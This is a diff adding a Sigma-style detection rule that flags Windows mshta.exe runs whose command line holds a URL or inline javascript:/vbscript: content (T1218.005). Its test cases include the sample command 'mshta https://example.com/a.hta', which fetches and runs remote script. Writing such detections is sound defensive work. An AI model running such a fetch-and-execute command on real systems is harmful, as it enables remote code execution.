@@ -1,0 +1,17 @@
+id: mshta-remote
+title: Mshta runs remote or inline script
+level: high
+tags: [attack.stealth, attack.t1218.005]
+logsource: {category: process_creation, product: windows}
+detection:
+  tool:
+    - Image|endswith: '\mshta.exe'
+    - OriginalFileName: 'MSHTA.EXE'
+  script:
+    CommandLine|contains: ['http://', 'https://', 'javascript:', 'vbscript:']
+  condition: tool and script
+tests:
+  match:
+    - {Image: 'C:\Windows\System32\mshta.exe', CommandLine: 'mshta https://example.com/a.hta'}
+  ignore:
+    - {Image: 'C:\Windows\System32\mshta.exe', CommandLine: 'mshta "C:\Program Files\Printer\help.hta"'}
